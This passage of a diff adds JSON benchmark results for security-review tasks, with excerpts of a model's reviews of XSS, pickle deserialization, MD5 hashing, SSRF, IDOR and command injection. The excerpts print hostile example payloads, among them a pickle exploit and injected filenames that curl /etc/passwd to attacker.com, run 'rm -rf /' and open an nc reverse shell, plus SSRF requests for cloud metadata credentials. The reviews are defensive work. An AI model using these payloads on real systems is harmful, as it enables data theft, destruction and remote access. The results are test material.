\u2014 **MEDIUM**\n\n`res.send(data)` does not set a `Content-Type`. If an attacker uploads an HTML/SVG file and tricks a victim into visiting the download URL, it can lead to **Stored XSS**.\n\n**Fix:**\n```javascript\nconst ext = path.extname(filename).toLowerCase();\nconst mimeTypes = {\n    '.pdf': 'application/pdf',\n    '.png': 'image/png',\n    '.jpg': 'image/jpeg',\n    '.txt': 'text/plain',\n};\nconst contentType = mimeTypes[ext] || 'application/octet-stream';\nres.setHeader('Content-Type', con... [truncated]"
+          }
+        },
+        {
+          "id": "04-insecure-deserialization",
+          "passed": true,
+          "elapsed_s": 9.7,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-insecure-deserialization",
+            "category": "security-review",
+            "response_length": 4182,
+            "response_excerpt": "# Security Review: Insecure Deserialization Endpoint\n\n## Critical Vulnerability: Remote Code Execution via `pickle.loads()`\n\n**CWE-502: Deserialization of Untrusted Data**\n\nThis is one of the most severe classes of vulnerabilities. `pickle.loads()` does not merely reconstruct data \u2014 it **executes arbitrary Python code** during deserialization. An attacker can craft a malicious pickle payload that runs system commands on the server.\n\n### Attack Example\n\nAn attacker can send a crafted payload like this:\n\n```python\nimport pickle\nimport os\nimport base64\n\nclass Exploit:\n    def __reduce__(self):\n        return (os.system, ('curl http://attacker.com/exfil?data=$(cat /etc/passwd)',))\n\npayload = base64.b64encode(pickle.dumps(Exploit()))\n# Attacker POSTs this as the 'state' field\n```\n\nWhen `pickle.loads(raw)` processes this, it calls `os.system(...)` on the server.\n\n---\n\n## Additional Issues\n\n| # | Issue | Severity |\n|---|-------|----------|\n| 1 | Insecure deserialization (`pickle.loads`) | **Critical** |\n| 2 | No authentication/authorization on the endpoint | High |\n| 3 | No integrity check (HMAC/signature) on serialized data | High |\n| 4 | No input validation or size limits | Medium |\n| 5 | Information disclosure in response | Low |\n\n---\n\n## Recommended Fix\n\nReplace `pickle` with a safe serialization format and add integrity verification:\n\n```python\nimport hmac\nimport hashlib\nimport json\nimport base64\nfrom flask import Flask, request, abort\n\napp = Flask(__name__)\n\nSECRET_KEY = b\"your-secret-key-from-env\"  # Load from environment variable\n\ndef sign(data: bytes) -> str:\n    \"\"\"Create an HMAC signature for integrity verification.\"\"\"\n    return hmac.new(SECRET_KEY, data, hashlib.sha256).hexdigest()\n\ndef verify_signature(data: bytes, signature: str) -> bool:\n    \"\"\"Constant-time comparison to prevent timing attacks.\"\"\"\n    return hmac.compare_digest(sign(data), signature)\n\n@app.route('/session/restore', methods=['POST'])\ndef restore_session():\n    # 1. Require authentication (e... [truncated]"
+          }
+        },
+        {
+          "id": "05-weak-crypto-hash",
+          "passed": true,
+          "elapsed_s": 12.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-weak-crypto-hash",
+            "category": "security-review",
+            "response_length": 6440,
+            "response_excerpt": "# Security Review: `UserRegistrationService`\n\n## Critical Vulnerabilities\n\n### 1. Use of MD5 for Password Hashing (Critical)\n\n**Problem:** MD5 is cryptographically broken. It is vulnerable to collision attacks and, more importantly for password storage, it is **extremely fast** \u2014 an attacker can compute billions of MD5 hashes per second on modern hardware.\n\n**Fix:** Use a purpose-built password hashing algorithm with a configurable work factor:\n\n```java\n// Option A: BCrypt (Spring Security)\nimport org.springframework.security.crypto.bcrypt.BCryptPasswordEncoder;\n\nBCryptPasswordEncoder encoder = new BCryptPasswordEncoder(12); // cost factor 12\nString hashedPassword = encoder.encode(plainPassword);\n\n// Option B: Argon2 (strongest current recommendation)\nimport org.springframework.security.crypto.argon2.Argon2PasswordEncoder;\n\nArgon2PasswordEncoder encoder = new Argon2PasswordEncoder(16, 32, 1, 65536, 3);\nString hashedPassword = encoder.encode(plainPassword);\n```\n\n---\n\n### 2. No Salt (Critical)\n\n**Problem:** Without a salt, two users with the same password produce identical hashes. This enables **rainbow table** attacks and allows an attacker to identify which users share passwords.\n\n**Fix:** BCrypt and Argon2 automatically generate and embed a unique salt per hash. If you must implement manually, use a cryptographically secure random salt:\n\n```java\nSecureRandom random = new SecureRandom();\nbyte[] salt = new byte[16];\nrandom.nextBytes(salt);\n```\n\n---\n\n### 3. No Key Stretching / Work Factor (High)\n\n**Problem:** A single hash iteration provides no resistance against brute-force. Modern GPUs and ASICs can test billions of candidates per second against unsalted MD5.\n\n**Fix:** Use algorithms with tunable cost parameters (BCrypt cost factor, Argon2 memory/time/parallelism parameters) as shown above.\n\n---\n\n## High-Severity Issues\n\n### 4. Password Stored as `String` (High)\n\n**Problem:** Java `String` objects are **immutable** and cannot be explicitly zeroed from memory. The pl... [truncated]"
+          }
+        },
+        {
+          "id": "06-ssrf",
+          "passed": true,
+          "elapsed_s": 14.1,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-ssrf",
+            "category": "security-review",
+            "response_length": 5884,
+            "response_excerpt": "# Security Review: `/fetch-preview` Endpoint\n\n## Critical Vulnerabilities\n\n### 1. Server-Side Request Forgery (SSRF) \u2014 **CRITICAL**\n\nThe user-supplied `url` parameter is passed directly to `requests.get()` with no validation. An attacker can force the server to make arbitrary HTTP requests to internal resources.\n\n**Attack examples:**\n```\n# Cloud metadata (AWS)\nGET /fetch-preview?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/\n\n# Internal services\nGET /fetch-preview?url=http://localhost:6379/\nGET /fetch-preview?url=http://10.0.0.5:9200/_cat/indices\n\n# Port scanning\nGET /fetch-preview?url=http://192.168.1.1:22/\n```\n\n**Fix:** Validate the resolved IP address against a blocklist of private/internal ranges, and resolve DNS *before* making the request to prevent DNS rebinding.\n\n```python\nimport ipaddress\nimport socket\nfrom urllib.parse import urlparse\n\nBLOCKED_NETWORKS = [\n    ipaddress.ip_network('10.0.0.0/8'),\n    ipaddress.ip_network('172.16.0.0/12'),\n    ipaddress.ip_network('192.168.0.0/16'),\n    ipaddress.ip_network('127.0.0.0/8'),\n    ipaddress.ip_network('169.254.0.0/16'),\n    ipaddress.ip_network('0.0.0.0/8'),\n    ipaddress.ip_network('::1/128'),\n    ipaddress.ip_network('fc00::/7'),\n    ipaddress.ip_network('fe80::/10'),\n]\n\ndef is_safe_url(url: str) -> bool:\n    parsed = urlparse(url)\n    if parsed.scheme not in ('http', 'https'):\n        return False\n    try:\n        ip = ipaddress.ip_address(socket.gethostbyname(parsed.hostname))\n    except (socket.gaierror, ValueError):\n        return False\n    return not any(ip in net for net in BLOCKED_NETWORKS)\n```\n\n---\n\n### 2. Open Redirect / Redirect-Based SSRF \u2014 **HIGH**\n\n`requests.get()` follows redirects by default (`allow_redirects=True`). Even if you block the initial URL, the target can issue a `302` redirect to an internal address.\n\n**Fix:** Disable redirects or re-validate after each redirect hop.\n\n```python\nresp = requests.get(target_url, timeout=5, allow_redirects=False)\n```\n\nOr use a cust... [truncated]"
+          }
+        },
+        {
+          "id": "07-broken-access-control",
+          "passed": true,
+          "elapsed_s": 11.1,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-broken-access-control",
+            "category": "security-review",
+            "response_length": 4645,
+            "response_excerpt": "# Security Review: `InvoiceController`\n\n## Critical Vulnerability: Insecure Direct Object Reference (IDOR) / Broken Object Level Authorization (BOLA)\n\n**CWE-639 / CWE-862**\n\nThis is the most severe issue. The endpoint authenticates the user but performs **zero authorization** on the resource itself. Any authenticated user can retrieve **any** invoice by simply changing the `invoiceId` in the URL:\n\n```\nGET /api/invoices/1    \u2192 returns invoice #1\nGET /api/invoices/2    \u2192 returns invoice #2\nGET /api/invoices/9999 \u2192 returns invoice #9999\n```\n\nThere is no check that the requesting user **owns** or is **authorized to view** that invoice.\n\n### Fix\n\nAdd an ownership/authorization check before returning the resource:\n\n```java\n@GetMapping(\"/{invoiceId}\")\npublic ResponseEntity<Invoice> getInvoice(\n        @PathVariable Long invoiceId,\n        @AuthenticationPrincipal User currentUser) {\n\n    Invoice invoice = invoiceRepository.findById(invoiceId)\n            .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));\n\n    // Authorization check: does this user own the invoice?\n    if (!invoice.getOwnerId().equals(currentUser.getId())) {\n        throw new ResponseStatusException(HttpStatus.FORBIDDEN);\n    }\n\n    return ResponseEntity.ok(invoice);\n}\n```\n\nOr, more robustly, use a **service-layer** check that also handles role-based access (e.g., admins can view all invoices):\n\n```java\n@GetMapping(\"/{invoiceId}\")\npublic ResponseEntity<Invoice> getInvoice(\n        @PathVariable Long invoiceId,\n        @AuthenticationPrincipal User currentUser) {\n\n    Invoice invoice = invoiceService.getInvoiceForUser(invoiceId, currentUser);\n    return ResponseEntity.ok(invoice);\n}\n```\n\n```java\n// InvoiceService.java\npublic Invoice getInvoiceForUser(Long invoiceId, User user) {\n    Invoice invoice = invoiceRepository.findById(invoiceId)\n            .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));\n\n    if (!invoice.getOwnerId().equals(user.getId()) && !user.hasRole(\"... [truncated]"
+          }
+        },
+        {
+          "id": "08-command-injection",
+          "passed": true,
+          "elapsed_s": 13.0,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-command-injection",
+            "category": "security-review",
+            "response_length": 5633,
+            "response_excerpt": "# Security Review: `/convert` Endpoint\n\n## 1. Command Injection (Critical)\n\n**Location:** `subprocess.run(cmd, shell=True, ...)`\n\nThe `filename` parameter is interpolated directly into a shell command string. Because `shell=True` is used, an attacker can break out of the intended command and execute arbitrary OS commands.\n\n**Exploit:**\n```\nfilename = \"test.pdf; curl http://attacker.com/exfil?data=$(cat /etc/passwd)\"\nfilename = \"test.pdf && rm -rf /\"\nfilename = \"test.pdf; nc attacker.com 4444 -e /bin/sh\"\n```\n\n**Fix:** Use `subprocess.run` with a list of arguments and `shell=False`:\n```python\nsubprocess.run(\n    [\"libreoffice\", \"--headless\", \"--convert-to\", \"pdf\",\n     \"--outdir\", \"/tmp/converted\",\n     f\"/tmp/uploads/{filename}\"],\n    check=True\n)\n```\n\n---\n\n## 2. Path Traversal (High)\n\n**Location:** `/tmp/uploads/{filename}` and `/tmp/converted/{pdf_name}`\n\nAn attacker can supply `filename = \"../../etc/passwd\"` to read arbitrary files on the system, or `filename = \"../../etc/shadow\"` to target sensitive files.\n\n**Fix:** Validate and sanitize the filename:\n```python\nimport os\nfrom werkzeug.utils import secure_filename\n\nfilename = secure_filename(request.form.get('filename'))\nif not filename:\n    abort(400, \"Invalid filename\")\n\n# Ensure the resolved path stays within the expected directory\nfilepath = os.path.realpath(f\"/tmp/uploads/{filename}\")\nif not filepath.startswith(\"/tmp/uploads/\"):\n    abort(400, \"Invalid path\")\n```\n\n---\n\n## 3. No Input Validation (High)\n\nThere is no check that:\n- The filename contains only safe characters\n- The file actually exists before conversion\n- The file has an expected extension (e.g., `.docx`, `.xlsx`)\n\n**Fix:**\n```python\nALLOWED_EXTENSIONS = {'.docx', '.xlsx', '.pptx', '.odt', '.ods'}\n\nfilename = secure_filename(request.form.get('filename'))\next = os.path.splitext(filename)[1].lower()\nif ext not in ALLOWED_EXTENSIONS:\n    abort(400, \"Unsupported file type\")\n\nfilepath = f\"/tmp/uploads/{filename}\"\nif not os.path.isfile(filepath):\n    abo... [truncated]"
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": []
+    },
+    {
+      "category": "long-context",
+      "n_pass": 0,
+      "n_total": 0,
+      "wall_s": 0.11898660659790039,
+      "returncode": 1,
+      "timed_out": false,
+      "tasks": [],
+      "artifact_count": 0,
+      "logs": []
+    }
+  ]
+}
